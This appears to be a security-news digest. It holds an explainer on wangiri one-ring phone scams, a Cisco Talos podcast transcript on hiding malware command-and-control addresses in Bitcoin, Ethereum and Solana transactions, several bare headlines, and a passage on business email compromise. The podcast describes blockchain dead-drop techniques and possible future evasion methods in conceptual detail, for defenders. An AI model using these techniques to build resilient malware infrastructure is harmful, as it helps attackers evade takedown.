-Evidence: first-party · single source · full text
-
-> It may feature an international dialling code or be spoofed to appear as a local number
-
-Scammers are past masters at using our humanity against us. That’s why they deploy social engineering tactics like urgency or FOMO to rush us into poor decision making. And it’s why they weaponize our innate curiosity to make their one-ring (“wangiri”) scams work so well.
-
-Wangiri fraud is happening increasingly frequently. Nearly half (45%) of global carriers polled by the Global Leaders' Forum (GLF) last year said they’d experienced a high volume of this type of scam, up from 38% in 2021. The percentage reporting a high financial impact increased from 21% to 32% over the same period.
-
-If the phone rang once and abruptly stopped, would you be tempted to call it back? There are a growing number of reasons to stop and think before you do so.
-
-How do one-ring scams work?
-
-Wangiri is a Japanese term that’s a combination of the words “one ring” and “cut.” The scams combine number spoofing, spamming and international revenue share fraud (IRSF) to part you with your money. The scam itself is disarmingly simple:
-
-You receive a phone call from an unfamiliar number. It may feature an international dialling code or be spoofed to appear as a local number. It rings once before the caller hangs up abruptly, leaving no message.
-
-Perhaps you were waiting for an important call for work, or are simply curious to know who it was. Either way, your curiosity is piqued so you call back.
-
-The call connects to a premium-rate international number which immediately starts costing your money. You might be kept on the line with an automated message, potentially explaining how you could win a prize or receive an important delivery.
-
-The scammers receive a share of the profits generated by the premium number.
-
-The extra money you end up paying, some of which will find its way into the pocket of the fraudster, comes from the premium-rate number and the fact it is likely to be an international call. For the scammers, automated software makes it easy to make these spam calls in large volumes at a relatively low cost. That means they only need a small percentage of recipients to fall for the scam to make it worth their while.
-
-According to the GLF, the top two most targeted countries globally are the US and UK.
-
-Are international numbers always suspicious?
-
-Not all calls from abroad should be treated with suspicion. You might receive legitimate incoming calls and messages from hotels and other businesses based overseas, or even local companies that use call centers abroad. The key is to spot the combination of warning signs: an unfamiliar number, an abrupt end to the connection, and potentially a string of similar calls coming in from different numbers.
-
-Bear in mind too that Calling Line Identification (CLI) or Caller ID spoofing is relatively easier for fraudsters to achieve today. This will enable them to show their international call as coming from a local number, which could persuade you to call back.
-
-Are wangiri calls getting more popular?
-
-One-call scams have been around for years. The FCC issued a warning about them as far back as 2019. But they appear to be growing in popularity. That’s because campaigns are relatively cheap and easy to operate, generating a decent RoI even if only a small number of victims call back. They can also be difficult for carriers to trace and block, given that international calls are often routed via various third parties. And if one number does get blocked, it’s simple for the fraudster to move onto another.
-
-To make their scam more convincing, fraudsters could follow up with a text message, using that old social engineering tactic of creating urgency to persuade you to call back. It could be something good (a time-limited offer or prize) or something bad (a fine or threat if you don’t call back). There are also reports that scammers are targeting businesses to generate automated callbacks, making them even more money before a human notices what’s happening.
-
-How can I stay safe from missed call scams?
-
-Operators are doing their best to improve validation of traffic and spot unusual call patterns, using AI-powered analytics. But sufficient international collaboration is still often lacking at a scale that could make a real impact on spam call volumes. That puts the onus on you to protect yourself from one-ring phone scams.
-
-Consider the following:
-
-If an unknown number calls and then stops after one or two rings, don’t call it back
-
-Check the number with a Google search to see if it is legitimate or associated with scams. However, be aware that scam numbers are constantly changing, so it may not have garnered any bad reviews at the time you get called
-
-Block it on your phone. Some manufacturers like Apple now flag possible spam calls automatically
-
-Check your phone bill to make sure there are no unexpected international or premium-rate call charges on there
-
-File a complaint with the FCC if you’ve started receiving a high volume of these calls
-
-I’ve already call back: what now?
-
-Don’t panic. Hang up the call immediately. Contact your mobile provider to look for suspicious premium-rate/international call charges and dispute them as fraud. If you handed over any sensitive personal or financial information, contact your bank and tell them what happened. They will be able to advise you how to secure your accounts. If you gave away a password, change it immediately on any site/app you use it.
-
-Phone-based scams are the price we pay for ubiquitous smartphone connectivity. If in doubt, ignore a caller you don’t recognize and check back once they’ve rung off.
-
-FAQ:
-
-What is a wangiri or one-ring phone scam?
-
-When scammers call you and hang up after a ring or two. The aim is usually for them to trick you into calling back and connecting to premium-rate numbers, which generates revenue for them.
-
-Should I call back a missed call from an unknown number?
-
-Never. It may be a scam. If the call is urgent the caller should leave you a voicemail. Always search for the number to see if it is legitimate first.
-
-Can a missed call cost me money?
-
-No. Only if you pick up the phone. It’s always worth looking at your bill though to double check.
-
-Why do I get calls that ring once? Should I call back an international number?
-
-Never call back an international number that you don’t recognize and which has rung only a couple of times before hanging up. It’s likely to be a scam.
-
-What if I called back a one-ring number?
-
-You’ll be connected to a premium-rate (and usually international) number which could cost you a great deal of money.
-
-How do I know if a missed call is a scam?
-
-There are a few red flags. It is an unfamiliar, often international number. It will have rung only once or twice before hanging up. And it may be one of several similar calls coming from different numbers.
-
-Can I be charged just for receiving a one-ring scam call?
-
-Not if you haven’t picked up. However, it’s always worth double-checking with your mobile provider.
-
-Are international missed calls always scams?
-
-No, it could be a legitimate business trying to get in touch with you, like a hotel, or a domestic company with a call center abroad. Still, it’s always best not to answer if you’re unsure and do an online search for the number.
-
-### [Using public blockchains for malware command and control](https://www.buzzsprout.com/2018149/20132459)
-2026-11-18 · Talos Takes · Cisco Security
-Evidence: press · single source · full text
-
-> So at this point, um uh I would say, in my opinion, the attackers uh actually needed uh a type of bulletin board that was highly available and uh it could blend with normal web traffic and most importantly, entirely uncensorable. You know, how how do they impact how an attacker sets up their dead drop and how the...
-
-Amy Ciminnisi 0:00
-
-Welcome to Talos Takes, where we discuss Cisco Talos latest research and security news. We break down complex topics for everyone, from beginner to expert, C suite to frontline. Hello and welcome to Talos Takes. If my voice is a little raspy, a little tired, that is because it is 7 a.m. here on the east coast of the US. Our guest is based in Singapore. It's a special treat where it is 8 p.m. So we're making do. But I'm very excited because today we're talking about the evolution of command and control infrastructure. A few episodes ago, we talked a little bit about ether hiding. Today we're going to do a deeper dive into how threat actors are hosting their C2 infrastructure on blockchains. And then also new findings from our researcher Chetan Ragu Prasad on UAT 126.43 that reveal the use of the overlord remote access Trojan or RAT. And this RAT embeds encrypted server URLs on the Solana blockchain. So Chetan, how are you doing?
-
-Chetan Raghuprasad 1:19
-
-Hi, Amy. Uh I'm doing good, thank you. And it's it really feels good to be here again.
-
-Amy Ciminnisi 1:26
-
-Yeah, yeah. Last time you were on was with Hazel a few months ago, right?
-
-Chetan Raghuprasad 1:32
-
-Yeah, that's right. That's right. Exactly.
-
-Amy Ciminnisi 1:34
-
-Yeah. Well, I'm glad to have you on. Let's let's jump right into it. So we have been tracking C2 infrastructure for a long time. Um we've had the DNS flux, we've had peer-to-peer networks. Um, can you walk us through how we got from these early methods to where we are today and what that looks like?
-
-Chetan Raghuprasad 1:56
-
-Yeah, sure, Amy. So it all started uh from uh very earlier days, I mean uh uh a couple of uh decades ago. And uh even uh we could see that sometimes uh even till date. But earlier, the command and control uh uh infrastructure which the attacker used to maintain was highly centralized and fragile. The malwares uh simply used to reach out to a hard-coded IP address or uh a single domain name. And uh once the defenders figured this out and uh they could just uh blacklist these IPs or seize the domains, which led to instantaneously diffusing uh the actors uh or the attacker's operations. So to survive these, the attackers needed to become a moving target that actually led to the era of uh fast flux uh DNS and domain generation algorithm, DGA techniques. So here, instead of uh having one domain, the malware would mathematically generate uh hundreds of uh potential uh domains a day, and attacker from those set of domains only needed uh a couple of those to register them and uh instrument that into their uh operations to successfully issue commands or to operate it as a uh C2 node or the C2 infrastructure. So it was uh like a relentless game of vacuum all for defenders, but eventually the security industry also got adapted and we got better at analyzing DNS traffic at scale and also spotting those uh DGA patterns and uh syncalling the domains before the attackers could even use them. So then uh after this, we started seeing the attackers um moving towards peer-to-peer, which is P2P uh network uh architecture, where uh an example which I would like to quote is uh uh game overs use botnet. Uh, in that uh intrusion, uh we have seen that there was no single server for the defenders or the law enforcement to take down. Uh instead, uh there were uh a couple of uh and the network of uh affected uh machine which actually uh was acting as a uh C2 nodes uh which can issue commands to the neighboring uh affected machines. Uh still uh the researchers and the security uh and the defenders eventually figured out how to map these uh P2P topologies, uh, and that also uh led these attackers to start thinking uh a different approach. And then we saw the domain fronting techniques uh which the attackers picked up, uh, wherein which their malware used to communicate to a legitimate domain or establish a handshake with a legitimate uh reputed domain uh which is uh available on a major CDN uh uh node, and uh then specifying a covert uh malicious uh host inside the encrypted HTTP host header. So with this, they were uh fronting um the legitimate domain uh in front of their actual uh infrastructure uh IP address or the domain names in their attacks. But that also led to the detections where the defenders uh could identify these techniques where the CDN nodes are under the control of the organizations, uh which led them to look towards the uh CDN logs and all, uh which made them uh kind of not that uh uh helpful to the attackers to continuously leverage on that technique, and then uh that forced them to uh go for a major uh evolution, which is hiding in the plain site. So, where attackers started using legitimate uh trusted platforms like uh Twitter, Telegram, and uh GitHub as a C2 channels, and again, here also all these platforms uh are under the control of uh uh corporate, and then the uh with the abuse um notification uh process or procedures, the researchers uh and defenders like once they identify these uh malicious domain, they could reach out to these uh uh organizations uh which host these platforms and uh issue a takedown request uh or to remove the malicious content from their uh platforms.
-
-Amy Ciminnisi 6:58
-
-So, what is it about public blockchains that makes them so attractive to threat actors?
-
-Chetan Raghuprasad 7:05
-
-So at this point, um uh I would say, in my opinion, the attackers uh actually needed uh a type of bulletin board that was highly available and uh it could blend with normal web traffic and most importantly, entirely uncensorable. Where in which the blockchain uh become a perfect option for them to start leveraging or abusing the blockchain uh technologies, uh, and uh that led them to this blockchain uh-based dead drops or creating the dead drops on the blockchain ledger. So here uh the attackers they can uh embed the encrypted commands of their uh C2 or domain or the IP address in the ledger uh within the transactions, or uh they can also write the location of their secondary payloads directly into the uh transaction uh into a ledger. So uh that's how uh uh this uh has led them to like today, what we are seeing the blockchain uh uh dead drop uh technique and or an option for their C2 infrastructure resilience.
-
-Amy Ciminnisi 8:21
-
-Yeah. And so you analyzed several different um networks in your research. So, like Bitcoin, Ethereum, Solana. Can you talk about some of the technical differences between these chains? You know, how how do they impact how an attacker sets up their dead drop and how the malware interacts with it?
-
-Chetan Raghuprasad 8:42
-
-Yeah. To talk about the uh differences actually it lies uh uh in their fundamental architecture, specifically uh whether uh uh it had they have to function as a simple ledger uh or a programmable computer or a high-throughput uh transaction logs. That's where the difference lies between this uh Bitcoin, Ethereum, and uh Solana uh blockchain or their transactions. So if we uh look into Bitcoin blockchain, so this Bitcoin blockchain, which is a kind of raw ledger and it is intentionally uh rigid. And uh the attackers or the users, like once they uh create the transactions and the transaction got validated and return into the ledger, and that transactions or any of the fields in that transaction cannot be modified. So earlier uh the attackers when they initially uh started leveraging uh this blockchain uh dead drop techniques, and in the Bitcoin transactions, they used a specific uh function called uh op underscore written, which appears as a field uh in the Bitcoin transactions, and uh it allowed the attackers or it will allow the users to write specific bytes of data into that uh op underscore return field. So, how the attackers instrumented it in their attack is uh they used to broadcast a small, often uh a very minimum or zero value kind of transaction uh to a specific wallet address which they control by embedding encrypted IP address or domains of their C2 servers into this OP underscore uh written feed. And then their malware was hard-coded with this specific wallet address, and uh, once that was implanted and run in the victim environment, it used to query the Bitcoin blockchain and looks at the transaction history of the uh transaction in that particular block. And after it retrieves those transaction history, uh it used to extract the op underscore uh written field data and decodes the routing instructions. So that's how uh they used to uh instrument the uh Bitcoin blockchain uh for their uh C2 resilience, but the limitations uh which they started facing was uh uh this blockchain is rigid, like I said uh earlier, and uh they didn't had any options to update their uh C2 domain names or the IP address uh or uh any commands related to their C2 infrastructure uh in a particular transaction that has already been uh registered to a ledger. So they had to again uh uh trigger a new transaction if their uh domain which was uh uh registered there is been detected and it's been blocked. So then uh they started uh looking towards another option uh uh into Ethereum blockchain or Ethereum network. So here in this Ethereum network uh with the help of uh Ethereum smart contracts, they were uh uh writing their uh encrypted or encoded messages related to the IP address or C2 or some specific uh configuration details or the commands into the Ethereum transactions which used to validate and written into the Ethereum blockchain. But before we look into how they actually instrumented into their intrusions or the attacks, I would like to talk a bit about uh the smart contracts. So this uh Ethereum smart contract is actually an autonomous software or I would say applications that are deployed directly uh to an address on the Ethereum network. The tiny applications are compiled into bytecodes and that will run on uh Ethereum virtual machines. So it is uh distributed across several independent nodes rather than uh hosted on a central server. So how the attacker started using this is uh they used to write a simple uh smart contract uh application or program whose sole purpose uh is to store the C2 domain as a variable into the transactions. And they deployed this to the blockchain, and uh in it has the capability to update that specific piece of information that they have written it as a variable to the transaction. So that is the main uh key point uh or uh a win situation for the uh threat actors uh to leverage this uh Ethereum smart chain. The attackers uh can use these smart contracts to uh update the message that has already been written into that particular transaction, and also the Ethereum transactions uh have a kind of small gas fee, uh, wherein uh blockchain or in the crypto transactions uh we see a particular amount called gas fee, which will uh which is similar to kind of transaction fees.
-
-Amy Ciminnisi 14:30
-
-Right.
-
-Chetan Raghuprasad 14:31
-
-So that is very minimum, and it also didn't cost them uh uh much. And uh once they do this uh uh setup uh in the blockchain and then the malwares they have engineered it to uh read a particular contract or the smart contract and then get the data uh within that particular contract using uh uh the legitimate RPC call which is called uh ETH underscore call via the public RPC endpoints like Infura, Ethereum, uh gateways, or like CloudFares. So why by doing this, uh they were able to get these encoded or encrypted data that is uh written into the transactions and then uh decode it and then use the C2 addresses. And we have seen a couple of examples in the external uh uh research reports where uh not only the C2 IP address or the domains have been uh uh hosted there, uh, but we also saw recently with the ClickFix uh URLs. I mean the clickfix URLs uh have been uh also uh staged on these uh smart contracts uh transactions and uh wherein which the malware uh or the uh code uh I saw in one of the reports they mentioned they use the Node.js type of malware and it retrieved this particular click fix URL, and uh from there the attack chain started to happen. So still we saw that uh in the malwares, uh, either the attacker has to provide the contract creator address or the specific Ethereum transaction address, and there is another uh entity called function address. So they have to or hard code this information in their malware for it to reach out to the Ethereum blockchain and look for the specific function address. So that is when they will uh get that piece of uh encrypted information which is embedded in that particular transaction. Uh so for the defenders or the reverse engineers who reverse those malwares and get those uh specific fields like function address or the contract creator address, so they can go to the Ethereum blockchain and uh search for that specific transaction and look those uh embedded uh data or information which the attacker has written there. The researchers have uh named this technique as ether hiding. So, ether hiding technique is uh quite popular today, and you've continued seeing many attacks uh or the intrusions leveraging these techniques.
-
-Amy Ciminnisi 17:18
-
-So, one of your blogs focuses on what we think is a North Korea-aligned actor using the Overlord rat um with Solana. So, can you walk me through this example so we can kind of see how this actually plays out for the attacker and what they're trying to achieve?
-
-Chetan Raghuprasad 17:38
-
-Recently one to two months ago, I mean, while uh doing the research, I found uh a specific uh binaries uh that was uh uh hosted on one of the uh staging servers controlled by the threat actor. And then uh we started analyzing that and uh we found that's an uh overload rat binary uh which is uh uh written in uh Golang. And that has the I would say the capability of implementing the C2 resilience using the Solana blockchain. This uh Solana blockchain uh uh or I would say Solana transaction memos. So uh in the Solana uh network uh uh this Solana program library, SPL Memo, which is what they call it as uh wherein in the Etherim network they call uh Ethereum smart contract. Here uh they call it as uh SPL memo program. So this actually SPL memo program uh is native to Solana network and it is pre-deployed directly within the Solana runtime. So it doesn't need any EVMs or like uh virtual machines uh to uh compile these into bytecodes and run the program. So this is direct. I mean uh direct and also another um advantage of this is uh uh it has the capability to like simply validate an arbitrary string of data which is passed to it uh in the form of like UTF-8 text or base 64 encoded binary data, and then it directly records it to the transaction's uh verified execution log. So that's the difference, and it is uh quite straightforward uh to the attackers, and also uh the solana transactions uh fees are like practically microscopic, so it is very minimum, and the attackers can rotate their deadrops or the configuration data that they have written into like almost virtually at zero cost, and also they can rely on the high throughput nature of the uh chain to quickly broadcast uh these new instructions. So they can do the setup at the blockchain uh uh end using these uh Solana SPL memo programs and the malwares which they use uh, like in this case or the recent research uh we found uh overload RAT implementing this technique where they were acquiring the SPL memo program address. So they reach out, uh the malware will uh reach out to the Solana blockchain and look for that SPL memo program address, and similar to the Bitcoin, uh like it retrieves the transaction uh history of that particular account and then look for an arbitrary string that is uh being embedded in that particular transaction. And this string uh usually is uh about 43 to 44 characters length, and they implement that logic in their malware to look for that particular embedded or encoded or encrypted string that they will get it and decrypt it and get the uh C2 instructions or the C2 domain or the IP address uh updated into their C2 specific modules modules of the RAT. So that will pick up the latest C2 address and it will reach out to the C2.
-
-Amy Ciminnisi 21:11
-
-So is the was this research your first encounter with it on the Solana blockchain?
-
-Chetan Raghuprasad 21:18
-
-Yeah, so the usage of this Solona blockchain technique is not the first time uh that is being um identified or uh detected. Okay. So uh we have if I remember the dates, yeah. I I would say earlier uh it has started uh being uh implemented by Lazarus group and they started using this uh uh Solno blockchain dead drop techniques uh uh in their attacks. And after that, we have also recently uh seen another report uh wherein which another Portuguese uh speaking uh actor have also used this overload rat, which leverage on this uh Solna block. On our blockchain. So we have started seeing these being employed by the uh attackers, and uh it is kind of evolving.
-
-Amy Ciminnisi 22:10
-
-Yeah. I mean, and I'm kind of curious, you know, security teams are used to the traditional playbook of like blocking domains, seizing IP addresses, working with registrars, things like that. Um and so we kind of get why that playbook falls apart here. Um, but if we can't just block that domain or host, what are effective ways for practitioners to like spot this traffic in the environment? And then, you know, what does normal versus malicious look like? And what should they do about it?
-
-Chetan Raghuprasad 22:52
-
-Yeah, yeah. So earlier, I mean, I would say the traditional playbook uh approach that we have. So, in that, like if we see a malicious domain, uh, the security team have a couple of options. Like the team can reach out to the registrar, like GoDaddy or Namecheap, uh, and uh they can uh put a request to uh suspend those domains. And if the server is hosting a payload, uh they can reach out to like law enforcement and uh uh get the subpoena and uh uh reach out to uh the hosting providers and physically seize the infrastructure or take down those malicious content uh or uh uh the particular host itself, or they can null root the IP addresses. So these were uh the options uh that uh we earlier uh or we have it in the traditional playbook. Uh, when uh we see this blockchain uh dead drop techniques, which what I feel is this traditional playbook will not entirely uh be more effective in uh uh containing the this uh dead drop or uh defending this uh dead drop technique, and also uh this is the reason that uh it ultimately uh pushes the defenders to completely change their strategy. Yeah, so instead of going with the traditional approach, the security teams have to move closer to the endpoint. I mean, they have to catch the malware in the memory, I mean they have to uh see or uh uh detect the behavioral uh anomalies of the malware that when it tries to execute a command, it reads from the chain or intercept the API calls at the host level, because the network infrastructure itself has entirely become bulletproof, so they have to go closer towards endpoint and uh start looking it into how it uh behavior behaves and operates within the memory. Because although the blockchain beforehand, uh, if we could say that blockchain is uh undetectable, but the malware is accessible to the researchers and the defenders. So, in that way, we can see that, and also for the network defenders, uh they need to deploy deep packet and full content inspection to analyze the actual uh behavioral context of the traffic to see some JSON RPC JSON specific format of data or the encoding uh data uh which is coming through uh the network or uh in that context, or look into the specific uh length of uh strings or the encrypted string which is which can be identified or detected uh in that uh particular traffic, which is what uh uh kind of suitable for defending uh this uh uh dead drop uh approach or the dead drop techniques.
-
-Amy Ciminnisi 25:51
-
-Right. And so I'm kind of curious, without being too alarmist or anything, like looking ahead. I mean, over the past several decades, we've seen this evolve so much. Where where do you see this evolving? Um, and like what should security teams be prioritizing right now to kind of stay ahead of you know these developments that might come?
-
-Chetan Raghuprasad 26:20
-
-Yeah, true, actually. So as we say, like defenders uh mature with these uh detection capabilities and uh uh like just we discussed that uh uh look closer into the behavioral uh aspects of that particular malware and all, the adversary tradecraft will also inevitably shift. So uh we are uh like anticipating that uh this on-chain C2 uh pipelines will move towards uh multi-chain fallback architectures where uh chaining uh loops across multiple cryptocurrency networks to evade single ecosystem blocks. So rather than uh just uh Ethereum smart contract or like just blocking the uh Solana uh network or the Solana blockchain, the chaining of uh chaining loop across like multiple cryptocurrency networks could happen or could evolve, and also uh these commercial RPC gateways uh implement uh stricter abuse detections. The attackers will likely route the RPC lookups through decentralized RPC aggregators, where this decentralized RPC aggregators like uh uh pocket network. So this actually eliminates uh the choking point for them. So uh how it works is um instead of routing uh traffic through one corporate provider, an aggregator acts as a uh massive uh routing layer. I mean, that distributes these RPC requests across uh various independent uh nodes, which are uh anonymous nodes, uh, which runs globally. So they can start leveraging this, which is uh kind of also we can call it as like logless networks. So we defenders or the researchers, we cannot go back to these corporate providers uh either to get the logs to uh analyze uh the intrusions or the transactions or uh the IP addresses which is related to the victims or something like that. And uh the next is uh they can leverage uh the dark mem mempool. I mean, uh they call it as uh private transaction uh relayers. So what is uh this mempool is uh whenever you do a cryptocurrency transactions, that transaction first sits in public uh mempool for a few seconds or minutes before it is being processed. I mean, before it is pushed to the validating network to validate the transaction, and then it will write it into the ledger. So before that, it will sit into this mempool, and then um if the researcher starts monitoring this uh public mempool uh to catch these actors rotating their infrastructure or uh giving defenders an earlier uh warning before the new C2 goes live. So they can uh start leveraging on these private transaction relayers. Uh, how it is designed is it is like uh a front run uh bot kind of thing where the users or the attackers can submit transactions directly to the validators instead of uh uh waiting it in the mempool, so they can bypass and they can directly submit it to the validators and so that it will be validated and return it to the uh ledger, so which kind of creates a uh blinder to the researchers if we think about uh monitoring the public mempool, and then the third option which I uh thought about is uh leveraging uh zero knowledge uh proof verification system, which they call ZKP verification system, uh, wherein which it allows uh the users or someone to prove uh a specific piece of information without actually revealing uh uh that information. So they can start leveraging this. I mean, in the uh malware context or the attacker context, this is fundamentally uh it changes how the payloads are protected from the defenders or uh researchers. Uh, wherein uh right now we have that if an attacker puts a C2 domain in a smart contract, like I mentioned earlier, anyone can uh uh go and uh query that contract. Uh if you reverse the binary and get the contract address or the function address, uh you can go and look it in the uh blockchain of that particular uh cryptocurrency network. Uh but with this uh ZKP uh ZKP, I mean uh zero knowledge proof, which will allow the attackers to implement this bulletproofing uh uh environment at uh completely. So it will uh completely blind that information or the uh transaction details at all.
-
-Amy Ciminnisi 31:51
-
-So what should I guess defenders do with all of this and how how should security teams try and stay ahead? Because that's that's you know scary uh scary possibilities.
-
-Chetan Raghuprasad 32:06
-
-Yeah, that's true. So uh one thing or the uh I would say the main thing is uh uh for for this uh public ledger, uh uh treating it as just a financial uh tracks. So we should start looking at it uh as an adversarial uh communication layer, like one of the adversarial communication layer. And uh then again uh that we discussed earlier, uh uh implementing uh the behavioral analysis of those uh uh malwares uh will really uh help the defenders and the security uh professionals to um effectively defend this uh approach which the attackers are uh implementing.
-
-Amy Ciminnisi 32:55
-
-Yeah. Wow. Chetan, thank you so much for coming on. This was incredibly useful. Um it was it was great, and I feel like I've learned a lot more about this. Thank you.
-
-Chetan Raghuprasad 33:10
-
-Thank you, Amy.
-
-Amy Ciminnisi 33:11
-
-Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show notes below. We will have a brand new episode for you in another two weeks. In the meantime, you can check out Beers with Talos or subscribe to our Threat Source newsletter, which comes out every Thursday. And until then, stay safe out there.
-
-### [Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage](https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5)
-2026-11-18 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
-### [Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams](https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5)
-2026-11-18 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
-### [KPMG Canada says client documents accessed in cybersecurity breach - National](https://news.google.com/rss/articles/CBMiZkFVX3lxTFBOWHhqQVdLOFVWMlg1eEJwOE5PVFd0SDFnQUQtX1drdm9scG9wZF9lQVRBcUdjRmNfbVlfT19CYUY3cVMwcXlmZlgtTzBuOGJHb09oOTViTkt6NllxWXFkaENCUFktUQ?oc=5)
-2026-11-18 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
-### [Hackers Abuse FortiGate and SonicWall VPN Access to Infiltrate Enterprise Networks](https://news.google.com/rss/articles/CBMiWEFVX3lxTFBUanlzVUg4dWx1Yy00UlhqdHN2SWI2MnkzaFJmS3R5X25HSGJyenZYTWx4WFY2T01ZVUk4T0lwVlUyd1BJeUdkWW1MTG9CZzFQdmUyRXpOMTbSAV5BVV95cUxNQmEwZTY1eHpUMWluQ0lBY3lERENjUEhDdktPU01UNnNEUGVUWnVlWUNYUDVjOG9TbmdKRnJHX3hKTGFtbTY2TEJQWHQwU1ZvMzFXR05kdkVVaS04dGJR?oc=5)
-2026-11-18 · Google News: SonicWall · Fortinet
-Evidence: aggregator · aggregator only · no text
-
-### [Cyber attacks on local government rise 242% in half-year](https://news.google.com/rss/articles/CBMikgFBVV95cUxQOVRmZ2JScUV4RnJ0VFBDdUpPdU9qc1lnS3BTdk42Y3lxWkdIQkExZDl1dEJsWmp0UG55b1pNaHlteWhMcUtYRUctSV83RWdkYm9IVEZNbTFhaHlFOEstX1BJTUpNU1V3MGJ0bi13a2xqcW80cU9iWFdlck51NGRWcXhISm9rX1BGWFNSOU5YZURodw?oc=5)
-2026-11-18 · Google News: SonicWall · SonicWall
-Evidence: aggregator · aggregator only · no text
-
-### [Hackers Use Stolen FortiGate VPN Credentials to Access Corporate Networks and Deploy Custom Malware](https://news.google.com/rss/articles/CBMicEFVX3lxTFBuR29xMjFLNjU2aUtSU2lUaFUzSmVBZ1MwdERWYVQwZXJnVkdHZVJrVzlrdVE3Ylc1RFdETUlBYjJveFVLOWRXR2REcVdhZ0RQZWVvNUJLRDR4cWIzekk5THZaMFpRTWFVSjlmV19IUkvSAXZBVV95cUxNR1RwNGh6X2ZuYjhvQTlEUnN0LVV1SzFXT1ZwTndDRURDTkwtRF9VTlgwMlhVcTYtQzV0aERWSU90dl9VaHRHRzUtRXFWV1M1RGc3aVdYT0xGY2JlR0kyT0l5ZU4yY2tFd3o3WGZqcXAzVmU0bWVn?oc=5)
-2026-11-18 · Google News: SonicWall · Fortinet
-Evidence: aggregator · aggregator only · no text
-
-### [How digital asset insurance can address theft and custody risks](https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5)
-2026-11-18 · Google News: EY · EY
-Evidence: aggregator · aggregator only · no text
-
-### [What Business Email Compromise (BEC) Looks Like & How to Catch It](https://www.huntress.com/blog/what-bec-looks-like)
-2026-11-18 · Huntress Blog · Huntress
-Evidence: first-party · single source · full text
-
-> 6% of Identity Threat Detection and Response (ITDR) signals so far in 2026, according to the Huntress Tragic Quadrant, our ranking of the top attacker techniques by impact
-
-If you're looking for a history lesson on your company's finances, start in your inbox, where you might find invoices and vendor details, along with the renewal haggling that shows exactly what you pay and to whom.
-
-Cybercriminals can be history buffs too. Digging through old email threads shows them exactly who to impersonate and how money actually moves. In 2025 alone, the FBI logged more than $20.8 billion in cybercrime losses, with roughly $3 billion tied to business email compromise (BEC), second only to investment fraud.
-
-Business email compromise (BEC) pays because it hides in the long-running vendor and billing conversations you already trust.
-
-"I'd notice if someone was in my inbox"
-
-You might assume you know the signs of an intruder lurking in your mailbox. We've all been trained to recognize the obvious, sloppy signs of phishing.
-
-BEC is stealthier. Often with the help of AI, attackers aim at specific targets by crafting legit-looking phishing and social engineering scams to steal credentials or session tokens for access and persistence. They set up inbox rules that quietly move messages into folders nobody checks, hiding their dirty work in plain sight. This gives them time to figure out how to route money to their own accounts straight from your mailbox.
-
-Here's how that attack chain plays out in a real Microsoft tenant. Huntress CEO Kyle Hanslovan breaks down how attackers sneak into Microsoft 365 mailboxes with low-fi resources to stage attacks like BEC.
-
-What the data says
-
-According to the FBI, reported BEC losses have climbed more than tenfold since 2015.
-
-Figure 1: Reported BEC losses by year. Source: FBI IC3 annual reports, 2015 to 2024.
-
-The Huntress 2026 Cyber Threat Report puts numbers behind the identity tradecraft that fuels BEC:
-
-Logins with a shady footprint made up 37% of the identity threats we tracked, often as the first step toward email compromise and wire fraud.
-
-Adversary-in-the-middle (AiTM) attacks, which steal a session token and let the attacker skip the password and the MFA prompt, accounted for 18.9% of identity-based threats in 2025.
-
-Mailbox manipulation and persistence, a key BEC technique, accounts for 24.6% of Identity Threat Detection and Response (ITDR) signals so far in 2026, according to the Huntress Tragic Quadrant, our ranking of the top attacker techniques by impact.
-
-How one gut check stopped a BEC attempt
-
-Latisha Edwards, Accounts Receivable Specialist on the Huntress billing team, received an email that looked like just every other order or renewal message in the queue. It referenced a real partner account with an order form that looked like the right next step.
-
-But something felt off. The order form had a "log in" link embedded in it, which didn't match how this partner usually handled business. Instead of clicking, Latisha emailed her contact at the partner to follow up. That follow-up confirmed the email was a BEC attempt, sent by someone impersonating the partner. Stopping this attack came down to one person slowing down long enough to ask a question. The email looked right because it sat inside a conversation the team already trusted.
-
-Figure 2: A real-world BEC email attempt caught by the Huntress billing team
-
-What you can do to slow down BEC
-
-Now that you've seen what BEC looks like in the wild, let's dig into what you can do about it.
-
-Encouraging your teammates to ask questions is the first step in a good defense against BEC. The Huntress billing team caught this one because Latisha felt safe asking about it.
-
-From there, build good mailbox hygiene habits. The attack can start in your mailbox or arrive as an email from someone posing as a partner, and each one calls for a different kind of check.
-
-For your own mailboxes, watch for inbox rules that don't seem to make sense. Set up alerts for any new forwarding rule, especially one that sends mail to an external domain.
-
-Figure 3: Hidden inbox rules in a 2026 token replay campaign.
-
